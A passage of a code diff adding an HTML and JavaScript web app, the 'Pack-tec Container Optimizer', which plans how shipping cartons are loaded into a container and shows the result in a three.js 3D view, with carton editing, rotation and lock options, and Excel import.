@@ -1,0 +1,2414 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Pack-tec Container Optimizer</title>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/xlsx/0.18.5/xlsx.full.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jszip/3.10.1/jszip.min.js"></script>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=DM+Sans:wght@300;400;500;600;700&family=JetBrains+Mono:wght@400;500;600&display=swap');
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{font-family:'DM Sans',sans-serif;background:#0a0a0f;color:#e0e0e0;overflow:hidden;height:100vh}
+  .app{display:grid;grid-template-columns:360px 1fr;grid-template-rows:56px 1fr;height:100vh}
+
+  /* HEADER */
+  .hdr{grid-column:1/-1;background:linear-gradient(135deg,#0f1923,#1a1a2e);border-bottom:1px solid #1e2a3a;display:flex;align-items:center;justify-content:space-between;padding:0 20px}
+  .hdr-left{display:flex;align-items:center;gap:12px}
+  .hdr-logo{height:32px;width:auto}
+  .hdr h1{font-size:14px;font-weight:600;color:#fff;letter-spacing:.5px}
+  .hdr h1 span{color:#7cb342}
+  .hdr-stats{display:flex;gap:20px}
+  .st{text-align:center}
+  .st-v{font-family:'JetBrains Mono',monospace;font-size:15px;font-weight:600;color:#fff}
+  .st-v.g{color:#4ade80}.st-v.o{color:#ff8c42}.st-v.b{color:#60a5fa}.st-v.p{color:#c084fc}.st-v.w{color:#fbbf24}
+  .st-l{font-size:8px;color:#6b7280;text-transform:uppercase;letter-spacing:1px}
+
+  /* SIDEBAR */
+  .side{background:#0f1318;border-right:1px solid #1e2a3a;overflow-y:auto;padding:12px}
+  .side::-webkit-scrollbar{width:4px}.side::-webkit-scrollbar-thumb{background:#333;border-radius:4px}
+  .sec{margin-bottom:14px}
+  .sec-t{font-size:9px;font-weight:600;text-transform:uppercase;letter-spacing:1.5px;color:#6b7280;margin-bottom:8px;display:flex;align-items:center;gap:6px}
+  .sec-t::before{content:'';width:3px;height:10px;background:#7cb342;border-radius:2px}
+
+  /* Container options */
+  .c-opts{display:flex;gap:4px;margin-bottom:6px}
+  .c-opt{flex:1;padding:6px 4px;background:#161b22;border:1px solid #1e2a3a;border-radius:6px;cursor:pointer;transition:all .2s;text-align:center}
+  .c-opt:hover{border-color:#7cb342}.c-opt.on{border-color:#7cb342;background:#1a2520;box-shadow:0 0 15px rgba(124,179,66,.08)}
+  .c-opt .cn{font-size:11px;font-weight:600;color:#fff}.c-opt .cd{font-family:'JetBrains Mono',monospace;font-size:8px;color:#6b7280;margin-top:1px}
+  
+  .c-dims-edit{display:grid;grid-template-columns:repeat(3, 1fr);gap:4px;padding:6px;background:#161b22;border:1px solid #1e2a3a;border-radius:6px}
+  .c-dim-field{display:flex;flex-direction:column;gap:2px}
+  .c-dim-field label{font-size:7px;color:#6b7280;text-transform:uppercase}
+  .c-dim-field input{width:100%;padding:4px 2px;background:#0f1318;border:1px solid #1e2a3a;border-radius:4px;color:#fff;font-family:'JetBrains Mono',monospace;font-size:10px;text-align:center}
+  .c-dim-field input:focus{border-color:#7cb342;outline:none}
+
+  .pallet-opts{display:grid;grid-template-columns:1fr auto;gap:6px;align-items:center}
+  .pallet-dims{display:grid;grid-template-columns:repeat(3, 1fr);gap:4px;margin-top:6px}
+  .pallet-dims.hidden{display:none}
+  .pallet-dims .c-dim-field input{font-size:9px;padding:3px 2px}
+
+  .carton-list{display:flex;flex-direction:column;gap:4px;max-height:200px;overflow-y:auto}
+  .carton-row{display:grid;grid-template-columns:16px 58px 1fr 32px 38px 20px 20px;align-items:center;gap:3px;padding:4px 5px;background:#161b22;border:1px solid #1e2a3a;border-radius:5px;font-size:10px}
+  .carton-row.locked-full{border-color:#ef4444;background:#1a1518}
+  .carton-row.locked-partial{border-color:#fbbf24;background:#1a1a18}
+  .c-color{width:12px;height:12px;border-radius:3px}
+  .c-name input{width:100%;padding:2px 3px;background:#0f1318;border:1px solid #1e2a3a;border-radius:3px;color:#fff;font-family:'JetBrains Mono',monospace;font-size:8px}
+  .c-name input:focus{border-color:#7cb342;outline:none}
+  .c-dims{display:flex;gap:1px;align-items:center}
+  .c-dims input{width:32px;padding:2px 1px;background:#0f1318;border:1px solid #1e2a3a;border-radius:3px;color:#fff;font-family:'JetBrains Mono',monospace;font-size:8px;text-align:center}
+  .c-dims input:focus{border-color:#7cb342;outline:none}
+  .c-dims span{color:#444;font-size:7px}
+  .c-wt input{width:100%;padding:2px 1px;background:#0f1318;border:1px solid #1e2a3a;border-radius:3px;color:#fbbf24;font-family:'JetBrains Mono',monospace;font-size:8px;text-align:center}
+  .c-wt input:focus{border-color:#7cb342;outline:none}
+  .c-qty input{width:100%;padding:2px 1px;background:#0f1318;border:1px solid #1e2a3a;border-radius:3px;color:#4ade80;font-family:'JetBrains Mono',monospace;font-size:9px;text-align:center;font-weight:600}
+  .c-qty input:focus{border-color:#7cb342;outline:none}
+  .c-rot{width:18px;height:18px;background:transparent;border:1px solid #333;border-radius:3px;color:#7cb342;cursor:pointer;font-size:11px;display:flex;align-items:center;justify-content:center;transition:all .2s}
+  .c-rot:hover{border-color:#7cb342;background:rgba(124,179,66,.08)}
+  .c-lock{width:18px;height:18px;background:transparent;border:1px solid #333;border-radius:3px;color:#555;cursor:pointer;font-size:9px;display:flex;align-items:center;justify-content:center;transition:all .2s}
+  .c-lock:hover{border-color:#7cb342;color:#7cb342}
+  .c-lock.full{border-color:#ef4444;color:#ef4444;background:rgba(239,68,68,.1)}
+  .c-lock.partial{border-color:#fbbf24;color:#fbbf24;background:rgba(251,191,36,.1)}
+  .c-del{width:18px;height:18px;background:transparent;border:1px solid #333;border-radius:3px;color:#666;cursor:pointer;font-size:10px;display:flex;align-items:center;justify-content:center;transition:all .2s}
+  .c-del:hover{border-color:#f87171;color:#f87171;background:rgba(248,113,113,.1)}
+  .c-header{display:grid;grid-template-columns:16px 58px 1fr 32px 38px 20px 20px;gap:3px;padding:0 5px 3px;font-size:7px;color:#555;text-transform:uppercase;letter-spacing:.5px}
+  .btn-add{padding:5px;background:transparent;border:1px dashed #333;border-radius:5px;color:#6b7280;font-family:'DM Sans',sans-serif;font-size:10px;cursor:pointer;transition:all .2s;margin-top:3px}
+  .btn-add:hover{border-color:#7cb342;color:#7cb342}
+  
+  .lock-modal{position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(0,0,0,.7);display:flex;align-items:center;justify-content:center;z-index:200;opacity:0;pointer-events:none;transition:opacity .2s}
+  .lock-modal.show{opacity:1;pointer-events:all}
+  .lock-modal-content{background:#161b22;border:1px solid #1e2a3a;border-radius:12px;padding:20px;min-width:280px;max-height:90vh;overflow-y:auto}
+  .lock-modal h3{color:#fff;font-size:14px;margin-bottom:12px}
+  .lock-modal label{display:flex;align-items:center;gap:8px;padding:10px;background:#0f1318;border:1px solid #1e2a3a;border-radius:6px;margin-bottom:8px;cursor:pointer;transition:all .2s;font-size:12px}
+  .lock-modal label:hover{border-color:#7cb342}
+  .lock-modal label.selected{border-color:#7cb342;background:#1a2520}
+  .lock-modal input[type=radio]{accent-color:#7cb342}
+  .lock-modal .partial-qty{margin-top:8px;display:none}
+  .lock-modal .partial-qty.show{display:flex;gap:8px;align-items:center}
+  .lock-modal .partial-qty input{width:80px;padding:8px;background:#0f1318;border:1px solid #1e2a3a;border-radius:6px;color:#fff;font-family:'JetBrains Mono',monospace}
+  .lock-modal .btns{display:flex;gap:8px;margin-top:16px}
+  .lock-modal .btn{flex:1;padding:10px;border:none;border-radius:6px;font-family:'DM Sans',sans-serif;font-size:12px;cursor:pointer}
+  .lock-modal .btn-cancel{background:#1e2a3a;color:#9ca3af}
+  .lock-modal .btn-confirm{background:#7cb342;color:#fff}
+
+  .btn-import{padding:5px 8px;background:#1e2a3a;border:1px solid #333;border-radius:5px;color:#9ca3af;font-family:'DM Sans',sans-serif;font-size:10px;cursor:pointer;transition:all .2s;display:flex;align-items:center;justify-content:center;gap:4px}
+  .btn-import:hover{border-color:#7cb342;color:#7cb342}
+  
+  .tog-row{display:flex;align-items:center;justify-content:space-between;padding:6px 8px;background:#161b22;border:1px solid #1e2a3a;border-radius:6px;font-size:11px}
+  .tog{width:32px;height:18px;background:#1e2a3a;border-radius:9px;position:relative;cursor:pointer;transition:all .3s}
+  .tog.on{background:#7cb342}
+  .tog::after{content:'';position:absolute;width:12px;height:12px;background:#fff;border-radius:50%;top:3px;left:3px;transition:all .3s}
+  .tog.on::after{left:17px}
+
+  .lnav{display:flex;align-items:center;gap:4px;background:#161b22;border:1px solid #1e2a3a;border-radius:6px;padding:4px 8px}
+  .lnav-btn{width:24px;height:24px;background:#1e2a3a;border:none;border-radius:4px;color:#fff;font-size:12px;cursor:pointer;transition:all .2s;display:flex;align-items:center;justify-content:center}
+  .lnav-btn:hover{background:#7cb342}
+  .lnav-info{flex:1;text-align:center}
+  .lnav-cur{font-family:'JetBrains Mono',monospace;font-size:12px;font-weight:600;color:#fff}
+  .lnav-lbl{font-size:8px;color:#6b7280}
+
+  .vtogs{display:flex;gap:2px;background:#161b22;border-radius:6px;padding:2px}
+  .vtog{flex:1;padding:5px;background:transparent;border:none;border-radius:4px;color:#6b7280;font-family:'DM Sans',sans-serif;font-size:9px;cursor:pointer;transition:all .2s}
+  .vtog.on{background:#7cb342;color:#fff;font-weight:600}
+
+  .btn-run{padding:10px;background:linear-gradient(135deg,#7cb342,#8bc34a);border:none;border-radius:6px;color:#fff;font-family:'DM Sans',sans-serif;font-size:12px;font-weight:600;cursor:pointer;transition:all .2s;letter-spacing:.5px;width:100%}
+  .btn-run:hover{transform:translateY(-1px);box-shadow:0 4px 20px rgba(124,179,66,.3)}
+  .btn-sec{padding:6px;background:transparent;border:1px solid #1e2a3a;border-radius:6px;color:#9ca3af;font-family:'DM Sans',sans-serif;font-size:10px;cursor:pointer;transition:all .2s;width:100%}
+  .btn-sec:hover{border-color:#7cb342;color:#fff}
+  .btn-sec.recording{border-color:#ef4444;color:#ef4444;animation:pulse 1s infinite}
+  @keyframes pulse{0%,100%{opacity:1}50%{opacity:0.5}}
+  .btns{display:flex;flex-direction:column;gap:4px}
+
+  .vbar{height:5px;background:#1e2a3a;border-radius:3px;overflow:hidden;margin-top:4px}
+  .vbar-f{height:100%;border-radius:3px;transition:all .5s}
+  .vbar-labels{display:flex;justify-content:space-between;margin-top:2px}
+  .vbar-labels span{font-family:'JetBrains Mono',monospace;font-size:8px;color:#6b7280}
+
+  .opt-log{font-family:'JetBrains Mono',monospace;font-size:7px;color:#888;background:#0a0c10;border:1px solid #1a1a2a;border-radius:5px;padding:6px;max-height:160px;overflow-y:auto;line-height:1.5}
+  .opt-log .hi{color:#4ade80;font-weight:600}.opt-log .try{color:#6b7280}.opt-log .best{color:#7cb342;font-weight:600}
+  .opt-log .dim{color:#60a5fa}.opt-log .rot{color:#c084fc}.opt-log .gap{color:#fbbf24}.opt-log .grid{color:#38bdf8}
+  .opt-log .sep{border-top:1px dashed #1e2a3a;margin:2px 0;display:block}
+  .opt-log .wall-hdr{color:#fff;font-weight:600;font-size:8px;margin-top:2px}
+  .opt-log .lock{color:#ef4444}
+  .opt-log .sku-line{display:flex;align-items:center;gap:4px;margin:1px 0}
+  .opt-log .sku-dot{width:8px;height:8px;border-radius:2px;display:inline-block}
+
+  .canvas-wrap{position:relative;overflow:hidden;background:radial-gradient(ellipse at center,#141820,#0a0a0f 70%)}
+  #c3d{width:100%;height:100%}
+  .c-overlay{position:absolute;bottom:12px;left:12px;right:12px;display:flex;justify-content:space-between;align-items:flex-end;pointer-events:none}
+  .c-hint{background:rgba(15,19,24,.85);border:1px solid #1e2a3a;border-radius:6px;padding:5px 10px;font-size:9px;color:#6b7280}
+  .c-hint kbd{background:#1e2a3a;padding:1px 4px;border-radius:3px;font-family:'JetBrains Mono',monospace;font-size:8px;color:#9ca3af}
+
+  /* SKU Legend in 3D view */
+
+  /* Legend canvas for video recording */
+  #legendCanvas{position:absolute;bottom:12px;left:12px;pointer-events:none;z-index:10}
+
+  .sku-legend{background:rgba(15,19,24,.9);border:1px solid #1e2a3a;border-radius:8px;padding:8px 10px;pointer-events:auto;max-width:200px}
+  .sku-legend-title{font-size:8px;color:#6b7280;text-transform:uppercase;letter-spacing:1px;margin-bottom:6px}
+  .sku-legend-item{display:flex;align-items:center;gap:6px;font-size:9px;color:#ccc;margin:3px 0}
+  .sku-legend-color{width:12px;height:12px;border-radius:3px;flex-shrink:0}
+  .sku-legend-info{display:flex;flex-direction:column;gap:1px;flex:1;min-width:0}
+  .sku-legend-name{font-weight:600;color:#fff;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+  .sku-legend-stats{font-family:'JetBrains Mono',monospace;font-size:7px;color:#6b7280}
+
+  .wall-ind{position:absolute;top:12px;right:12px;background:rgba(15,19,24,.9);border:1px solid #1e2a3a;border-radius:8px;padding:10px;min-width:140px}
+  .wall-ind-t{font-size:8px;text-transform:uppercase;letter-spacing:1px;color:#6b7280;margin-bottom:5px}
+  .wall-bars{height:140px;display:flex;gap:2px;align-items:flex-end}
+  .wbar{flex:1;background:#1e2a3a;border-radius:2px 2px 0 0;min-width:5px;transition:all .4s;position:relative;cursor:pointer}
+  .wbar.on{background:linear-gradient(to top,#7cb342,#8bc34a);box-shadow:0 0 8px rgba(124,179,66,.3)}
+  .wbar.done{background:#2d4a3e}
+  .wbar-l{position:absolute;bottom:-12px;left:50%;transform:translateX(-50%);font-family:'JetBrains Mono',monospace;font-size:6px;color:#555}
+
+  .xsec-panel{position:absolute;bottom:45px;left:12px;background:rgba(10,12,16,.95);border:1px solid #1e2a3a;border-radius:9px;padding:12px;min-width:300px;max-width:460px;transition:all .3s;z-index:50}
+  .xsec-panel.hidden{opacity:0;pointer-events:none;transform:translateY(10px)}
+  .xsec-hdr{display:flex;justify-content:space-between;align-items:center;margin-bottom:8px}
+  .xsec-title{font-size:11px;font-weight:600;color:#fff}
+  .xsec-sub{font-family:'JetBrains Mono',monospace;font-size:8px;color:#6b7280}
+  .xsec-close{background:none;border:1px solid #333;border-radius:4px;color:#666;width:20px;height:20px;cursor:pointer;font-size:11px;display:flex;align-items:center;justify-content:center;transition:all .2s}
+  .xsec-close:hover{border-color:#f87171;color:#f87171}
+  .xsec-canvas-wrap{position:relative;background:#080a0e;border:1px solid #1a1a2e;border-radius:5px;overflow:hidden}
+  .xsec-canvas-wrap canvas{display:block}
+  .xsec-legend{display:flex;flex-wrap:wrap;gap:6px;margin-top:6px}
+  .xsec-leg-item{display:flex;align-items:center;gap:3px;font-size:7px;color:#9ca3af}
+  .xsec-leg-swatch{width:8px;height:8px;border-radius:2px}
+  .xsec-leg-dims{font-family:'JetBrains Mono',monospace;color:#bbb}
+
+  .ttip{position:absolute;background:rgba(15,19,24,.95);border:1px solid #7cb342;border-radius:6px;padding:6px 10px;pointer-events:none;opacity:0;transition:opacity .2s;z-index:100;font-size:10px}
+  .ttip.vis{opacity:1}
+  .ttip .tt-n{font-weight:600;color:#7cb342;margin-bottom:2px}
+  .ttip .tt-i{color:#9ca3af;font-family:'JetBrains Mono',monospace;font-size:8px}
+
+  @keyframes fadeIn{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:translateY(0)}}
+  .sec{animation:fadeIn .4s ease forwards}
+
+  /* Rotation Modal Styles */
+  .rot-grid{
+    display:grid;
+    grid-template-columns:repeat(3, 1fr);
+    gap:10px;
+    margin-top:10px;
+  }
+  .rot-item{
+    background:#0f1318;
+    border:2px solid #1e2a3a;
+    border-radius:10px;
+    padding:10px;
+    cursor:pointer;
+    transition:all .2s;
+    text-align:center;
+  }
+  .rot-item:hover{
+    border-color:#7cb342;
+    transform:translateY(-2px);
+  }
+  .rot-item.disabled{
+    opacity:0.5;
+    border-style:dashed;
+    border-color:#444;
+  }
+  .rot-item.selected{border-color:#4ade80; box-shadow:0 0 0 1px rgba(74,222,128,0.25) inset;}
+  .rot-toggle{margin-top:8px; display:inline-flex; align-items:center; justify-content:center; gap:6px;
+    font-size:11px; font-family:'JetBrains Mono',monospace; padding:4px 10px; border-radius:999px;
+    border:1px solid #334155; background:#0b1220; color:#e5e7eb; cursor:pointer; user-select:none;}
+  .rot-toggle.off{opacity:0.65;}
+
+  .rot-item.disabled .rot-status{
+    color:#ef4444;
+  }
+  .rot-label{
+    font-family:'JetBrains Mono',monospace;
+    font-size:13px;
+    font-weight:700;
+    color:#fff;
+    margin-bottom:4px;
+  }
+  .rot-dims{
+    font-size:11px;
+    color:#94a3b8;
+    margin-bottom:6px;
+  }
+  .rot-status{
+    font-size:10px;
+    padding:2px 8px;
+    border-radius:12px;
+    background:rgba(124,179,66,.2);
+    color:#7cb342;
+    display:inline-block;
+  }
+  .rot-item.disabled .rot-status{
+    background:rgba(239,68,68,.2);
+  }
+  
+  /* 3D Preview Container */
+  .rot-preview-container{
+    width:100%;
+    height:200px;
+    background:#0b1220;
+    border-radius:10px;
+    margin-bottom:15px;
+    position:relative;
+    overflow:hidden;
+    border:1px solid #233047;
+  }
+  .rot-preview-canvas{
+    width:100%;
+    height:100%;
+    display:block;
+  }
+  .rot-preview-labels{
+    position:absolute;
+    bottom:8px;
+    left:10px;
+    right:10px;
+    display:flex;
+    justify-content:space-between;
+    font-family:'JetBrains Mono',monospace;
+    font-size:11px;
+    color:#e5e7eb;
+    pointer-events:none;
+    text-shadow:0 1px 2px rgba(0,0,0,0.8);
+  }
+  .rot-preview-title{
+    position:absolute;
+    top:8px;
+    left:10px;
+    font-size:11px;
+    color:#7cb342;
+    font-weight:600;
+    pointer-events:none;
+  }
+</style>
+</head>
+<body>
+<div class="app">
+  <div class="hdr">
+    <div class="hdr-left">
+      <svg class="hdr-logo" viewBox="0 0 120 36" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <path d="M8 28V8h8c4.4 0 8 3.6 8 8s-3.6 8-8 8H12v4H8zm4-8h4c2.2 0 4-1.8 4-4s-1.8-4-4-4h-4v8z" fill="#7cb342"/>
+        <path d="M28 20v-4h4v-4h4v4h4v4h-4v4h-4v-4h-4z" fill="#8bc34a"/>
+        <text x="44" y="24" font-family="DM Sans" font-size="14" font-weight="600" fill="#7cb342">Pack-tec</text>
+      </svg>
+      <h1>Container <span>Optimizer</span></h1>
+    </div>
+    <div class="hdr-stats">
+      <div class="st"><div class="st-v g" id="sUtil">--</div><div class="st-l">Utilization</div></div>
+      <div class="st"><div class="st-v o" id="sBoxes">--</div><div class="st-l">Cartons</div></div>
+      <div class="st"><div class="st-v b" id="sVol">--</div><div class="st-l">Volume</div></div>
+      <div class="st"><div class="st-v w" id="sWeight">--</div><div class="st-l">Weight</div></div>
+      <div class="st"><div class="st-v p" id="sWalls">--</div><div class="st-l">Walls</div></div>
+    </div>
+  </div>
+
+  <div class="side">
+    <div class="sec">
+      <div class="sec-t">Container</div>
+      <div class="c-opts">
+        <div class="c-opt" data-type="20ft" onclick="selContainer(this)"><div class="cn">20'</div><div class="cd">5.9×2.35×2.39</div></div>
+        <div class="c-opt on" data-type="40ft" onclick="selContainer(this)"><div class="cn">40'</div><div class="cd">12.0×2.35×2.39</div></div>
+        <div class="c-opt" data-type="40hc" onclick="selContainer(this)"><div class="cn">40' HC</div><div class="cd">12.0×2.35×2.69</div></div>
+      </div>
+      <div class="c-dims-edit">
+        <div class="c-dim-field"><label>Length cm</label><input type="number" id="cLen" step="0.1" value="1203" onchange="updateContainerDims()"></div>
+        <div class="c-dim-field"><label>Width cm</label><input type="number" id="cWid" step="0.1" value="235" onchange="updateContainerDims()"></div>
+        <div class="c-dim-field"><label>Height cm</label><input type="number" id="cHei" step="0.1" value="239" onchange="updateContainerDims()"></div>
+      </div>
+    </div>
+
+    <div class="sec">
+      <div class="sec-t">Cartons</div>
+      <div style="display:flex;gap:4px;margin-bottom:6px">
+        <button class="btn-import" onclick="document.getElementById('xlsxInput').click()">📥 Import Excel</button>
+        <input type="file" id="xlsxInput" accept=".xlsx,.xls,.csv" style="display:none" onchange="importExcel(event)">
+      </div>
+      <div class="c-header"><span></span><span>Name</span><span>L × W × H</span><span>kg</span><span>Qty</span><span>↻</span><span>🔒</span><span></span></div>
+      <div class="carton-list" id="cartonList"></div>
+      <button class="btn-add" onclick="addCarton()">+ Add Carton</button>
+    </div>
+
+    <div class="sec">
+      <div class="pallet-opts">
+        <div class="tog-row" style="flex:1"><span>Pallets</span><div id="palTog" class="tog" onclick="togPallet()"></div></div>
+        <div class="tog-row" style="flex:1"><span>Depth mixing</span><div id="mixTog" class="tog" onclick="togDepthMix()"></div></div>
+      </div>
+      <div class="pallet-dims hidden" id="palletDims">
+        <div class="c-dim-field"><label>Pallet L</label><input type="number" id="palL" value="120" onchange="updatePalletDims()"></div>
+        <div class="c-dim-field"><label>Pallet W</label><input type="number" id="palW" value="80" onchange="updatePalletDims()"></div>
+        <div class="c-dim-field"><label>Pallet H</label><input type="number" id="palHt" value="15" onchange="updatePalletDims()"></div>
+      </div>
+    </div>
+
+    <div class="sec">
+      <div class="sec-t">Wall Navigation</div>
+      <div class="lnav">
+        <button class="lnav-btn" onclick="prevWall()">◀</button>
+        <div class="lnav-info"><div class="lnav-cur" id="wallCur">ALL</div><div class="lnav-lbl">Walls</div></div>
+        <button class="lnav-btn" onclick="nextWall()">▶</button>
+      </div>
+    </div>
+
+    <div class="sec">
+      <div class="sec-t">View</div>
+      <div class="vtogs">
+        <button class="vtog on" onclick="setView('3d',this)">3D</button>
+        <button class="vtog" onclick="setView('top',this)">Top</button>
+        <button class="vtog" onclick="setView('front',this)">Front</button>
+        <button class="vtog" onclick="setView('side',this)">Side</button>
+      </div>
+    </div>
+
+    <div class="sec">
+      <div class="sec-t">Space Usage</div>
+      <div class="vbar"><div class="vbar-f" id="volFill" style="width:0;background:linear-gradient(90deg,#4ade80,#4ade80)"></div></div>
+      <div class="vbar-labels"><span id="volUsed">0 CBM</span><span id="volMax">67 CBM</span></div>
+    </div>
+
+    <div class="sec">
+      <div class="sec-t">Optimization Log</div>
+      <div class="opt-log" id="optLog">Ready. Add cartons and click OPTIMIZE.</div>
+    </div>
+
+    <div class="sec">
+      <div class="btns">
+        <button class="btn-run" onclick="runOptimizer()">▶ OPTIMIZE LOADING</button>
+        <button class="btn-sec" id="playBtn" onclick="playAnim()">⏵ Play Load Sequence</button>
+        <button class="btn-sec" id="dlWallsBtn" onclick="downloadGroupedWallsPNG()">📥 Download Walls PNG</button>
+        <button class="btn-sec" onclick="resetAll()">↺ Reset View</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="canvas-wrap">
+    <canvas id="c3d"></canvas>
+    <canvas id="legendCanvas" width="220" height="200" style="display:none"></canvas>
+    <div class="ttip" id="ttip"><div class="tt-n">SKU</div><div class="tt-i">dims</div><div class="tt-i">rot</div><div class="tt-i">pos</div></div>
+    <div class="wall-ind" id="wallInd"><div class="wall-ind-t">Walls (Back → Door)</div><div class="wall-bars" id="wallBars"></div></div>
+
+    <div class="xsec-panel hidden" id="xsecPanel">
+      <div class="xsec-hdr">
+        <div>
+          <div class="xsec-title" id="xsecTitle">Wall 1 — Front View</div>
+          <div class="xsec-sub" id="xsecSub">Depth: 60cm</div>
+        </div>
+        <button class="xsec-close" onclick="hideXsec()">×</button>
+      </div>
+      <div class="xsec-canvas-wrap"><canvas id="xsecCanvas" width="420" height="260"></canvas></div>
+      <div class="xsec-legend" id="xsecLegend"></div>
+    </div>
+
+    <div class="c-overlay">
+      <div style="display:flex;flex-direction:column;gap:8px;">
+        <div class="sku-legend" id="skuLegend"></div>
+        <div class="c-hint"><kbd>Drag</kbd> Rotate <kbd>Scroll</kbd> Zoom</div>
+      </div>
+      <div class="c-hint" id="hoverTxt">Hover cartons for details</div>
+    </div>
+  </div>
+</div>
+
+<div class="lock-modal" id="lockModal">
+  <div class="lock-modal-content">
+    <h3>Lock Priority for <span id="lockSkuName">SKU</span></h3>
+    <label id="lockOpt0" class="selected"><input type="radio" name="lockType" value="none" checked> No lock (best-fit)</label>
+    <label id="lockOpt1"><input type="radio" name="lockType" value="full"> 🔒 Full lock (must load ALL)</label>
+    <label id="lockOpt2"><input type="radio" name="lockType" value="partial"> 🔢 Partial lock (minimum qty)</label>
+    <div class="partial-qty" id="partialQtyWrap">
+      <span>Minimum:</span>
+      <input type="number" id="partialQtyInput" min="1" value="1">
+    </div>
+    <div class="btns">
+      <button class="btn btn-cancel" onclick="closeLockModal()">Cancel</button>
+      <button class="btn btn-confirm" onclick="confirmLock()">Confirm</button>
+    </div>
+  </div>
+</div>
+
+<!-- Rotation selection modal (per SKU) -->
+<div class="lock-modal" id="rotModal">
+  <div class="lock-modal-content" style="min-width:520px;max-width:720px;">
+    <h3>Allowed rotations for <span id="rotSkuName">SKU</span></h3>
+    <div style="color:#94a3b8;font-size:12px;margin:-6px 0 12px 0;">Click an orientation to allow/forbid it. Disabled rotations will never be used.</div>
+    
+    <!-- 3D Preview -->
+    <div class="rot-preview-container" id="rotPreviewContainer">
+      <canvas id="rotPreviewCanvas" class="rot-preview-canvas"></canvas>
+      <div class="rot-preview-title">3D Preview</div>
+      <div class="rot-preview-labels">
+        <span id="rotLblL">L: -</span>
+        <span id="rotLblW">W: -</span>
+        <span id="rotLblH">H: -</span>
+      </div>
+    </div>
+    
+    <div id="rotGrid" class="rot-grid"></div>
+    <div class="btns" style="margin-top:14px;">
+      <button class="btn btn-cancel" onclick="closeRotModal()">Close</button>
+    </div>
+  </div>
+</div>
+
+<script>
+const SKU_COLORS = [
+  0x4ade80, 0x60a5fa, 0xf472b6, 0xfbbf24, 0xa78bfa,
+  0x34d399, 0xf87171, 0x38bdf8, 0xfb923c, 0xa3e635
+];
+
+const CONTAINER_PRESETS = {
+  '20ft': { L: 590, W: 235, H: 239, cbm: 33, maxKg: 26000 },
+  '40ft': { L: 1203, W: 235, H: 239, cbm: 67, maxKg: 28000 },
+  '40hc': { L: 1203, W: 235, H: 269, cbm: 76, maxKg: 28000 }
+};
+
+let curContainerType = '40ft';
+let containerDims = { L: 1203, W: 235, H: 239, cbm: 67, maxKg: 28000 };
+let usePallets = false;
+let allowDepthMix = false;
+let palletDims = { L: 120, W: 80, H: 15 };
+
+let cartons = [
+  { name: 'SKU-A', l: 60, w: 40, h: 30, weight: 5, qty: 100, lock: 'none', lockQty: 0, allowedRots: [true,true,true,true,true,true] },
+  { name: 'SKU-B', l: 40, w: 30, h: 25, weight: 3, qty: 150, lock: 'none', lockQty: 0, allowedRots: [true,true,true,true,true,true] }
+];
+
+let placedBoxes = [];
+let skuSummary = [];
+let totalWalls = 0;
+let curWall = -1;
+let isAnimating = false;
+let lockEditIdx = -1;
+let rotEditIdx = -1;
+
+// 3D Preview variables for rotation modal
+let rotPreviewScene, rotPreviewCamera, rotPreviewRenderer, rotPreviewMesh, rotPreviewEdges;
+let rotPreviewAnimationId = null;
+
+function ensureAllowedRots(c){
+  if(!c) return;
+  if(!Array.isArray(c.allowedRots) || c.allowedRots.length !== 6){
+    c.allowedRots = [true,true,true,true,true,true];
+  }
+}
+
+// Video recording
+let mediaRecorder = null;
+let recordedChunks = [];
+let isRecording = false;
+
+let scene, camera, renderer, containerGroup;
+let boxMeshes = [];
+let hoveredBox = null;
+const raycaster = new THREE.Raycaster();
+const mouse = new THREE.Vector2();
+
+function init3D() {
+  const wrap = document.querySelector('.canvas-wrap');
+  scene = new THREE.Scene();
+  camera = new THREE.PerspectiveCamera(45, wrap.clientWidth / wrap.clientHeight, 0.1, 1000);
+  camera.position.set(14, 8, 10);
+  camera.lookAt(6, 1.2, 1.2);
+
+  renderer = new THREE.WebGLRenderer({ canvas: document.getElementById('c3d'), antialias: true, alpha: true });
+  renderer.setSize(wrap.clientWidth, wrap.clientHeight);
+  renderer.setPixelRatio(Math.min(window.devicePixelRatio, 2));
+  renderer.shadowMap.enabled = true;
+
+  const amb = new THREE.AmbientLight(0xffffff, 0.5);
+  scene.add(amb);
+  const dir = new THREE.DirectionalLight(0xffffff, 0.8);
+  dir.position.set(10, 20, 10);
+  dir.castShadow = true;
+  scene.add(dir);
+
+  buildContainer();
+  setupControls();
+  animate();
+  window.addEventListener('resize', onResize);
+  renderer.domElement.addEventListener('mousemove', onMouse);
+}
+
+function buildContainer() {
+  if (containerGroup) scene.remove(containerGroup);
+  const g = new THREE.Group();
+  const L = containerDims.L / 100, W = containerDims.W / 100, H = containerDims.H / 100;
+
+  const fl = new THREE.Mesh(
+    new THREE.PlaneGeometry(L, W),
+    new THREE.MeshStandardMaterial({ color: 0x1a1a2e, roughness: 0.8, transparent: true, opacity: 0.8 })
+  );
+  fl.rotation.x = -Math.PI / 2;
+  fl.position.set(L/2, 0.001, W/2);
+  fl.receiveShadow = true;
+  g.add(fl);
+
+  const edges = new THREE.LineSegments(
+    new THREE.EdgesGeometry(new THREE.BoxGeometry(L, H, W)),
+    new THREE.LineBasicMaterial({ color: 0x334455 })
+  );
+  edges.position.set(L/2, H/2, W/2);
+  g.add(edges);
+
+  const wm = new THREE.MeshStandardMaterial({ color: 0x1e2a3a, transparent: true, opacity: 0.06, side: THREE.DoubleSide });
+  const back = new THREE.Mesh(new THREE.PlaneGeometry(L, H), wm);
+  back.position.set(L/2, H/2, 0); g.add(back);
+  const left = new THREE.Mesh(new THREE.PlaneGeometry(W, H), wm);
+  left.rotation.y = Math.PI/2; left.position.set(0, H/2, W/2); g.add(left);
+
+  const doorMat = new THREE.LineBasicMaterial({ color: 0x7cb342, transparent: true, opacity: 0.3 });
+  const doorPts = [
